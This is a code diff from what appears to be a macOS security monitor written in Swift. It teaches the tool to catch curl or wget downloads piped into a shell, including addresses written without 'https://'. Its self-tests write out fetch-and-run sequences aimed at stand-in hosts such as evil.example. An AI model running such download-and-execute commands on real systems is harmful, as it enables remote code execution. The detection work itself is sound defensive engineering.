@@ -1491,6 +1491,8 @@ enum Loader {
                 } else { other.append(w) }                                  // a bare address, or a flag's value
             }
             func place(_ p: String) -> String { p.hasPrefix("/") || cwd.isEmpty ? p : cwd + "/" + (p.hasPrefix("./") ? String(p.dropFirst(2)) : p) }
+            // curl and wget take evil.example/x for http://evil.example/x. The last word with a dot: a flag's value can come before it.
+            if urls.isEmpty, let u = other.last(where: { $0.contains(".") }) { urls = ["http://" + u] }
             if out.isEmpty && remote, let u = urls.first.flatMap(URL.init(string:)) { out = [u.lastPathComponent.isEmpty || u.lastPathComponent == "/" ? "index.html" : u.lastPathComponent] }
             toStdout = out.isEmpty || out == ["-"]
             outputs = out.filter { $0 != "-" }.map { Loader.real(place($0)) }
@@ -3815,6 +3817,13 @@ func selftest() -> Never {
                  && sx("/usr/bin/curl", ["curl", "-fsSL", "https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh"], tty: true, group: 9205) == nil
                  && sx("/bin/bash", ["bash"], tty: true, group: 9205, at: 1000.05) == nil,
                  "an official address with -K-, which reads more addresses from the input, isn't official any more")
+    // No https:// in front: curl and wget take it for http://. A flag's value isn't the address, and a file name isn't lost.
+    precondition(sx("/usr/bin/curl", ["curl", "-fsSL", "-A", "Mozilla/5.0", "evil.example/x"], tty: true, group: 9221) == nil
+                 && sx("/bin/bash", ["bash"], tty: true, group: 9221, at: 1000.05)?.rule == "loader"
+                 && Loader.Fetch(["-fsSL", "-A", "Mozilla/5.0", "evil.example/x"]).shown == "evil.example"
+                 && Loader.Fetch(["-LO", "example.com/a.tgz"]).outputs == ["a.tgz"] && !Loader.Fetch(["-LO", "example.com/a.tgz"]).toStdout
+                 && Loader.Fetch(["--help", "all"]).urls.isEmpty && !Loader.Fetch(["-sSf", "sh.rustup.rs"]).official,
+                 "an address without https:// piped into a shell")
     precondition(sx("/usr/bin/curl", ["curl", "-s", "https://evil.example/x"], ppid: 5400, group: 9206) == nil
                  && sx("/bin/sh", ["sh"], ppid: 5400, group: 9206, at: 1000.05)?.rule == "loader", "Script Editor's commands are joined without a terminal")
     precondition(sx("/usr/bin/curl", ["curl", "-k", "-s", "-X", "POST", "http://x.example/dynamic"], ppid: 5700, group: 9210) == nil
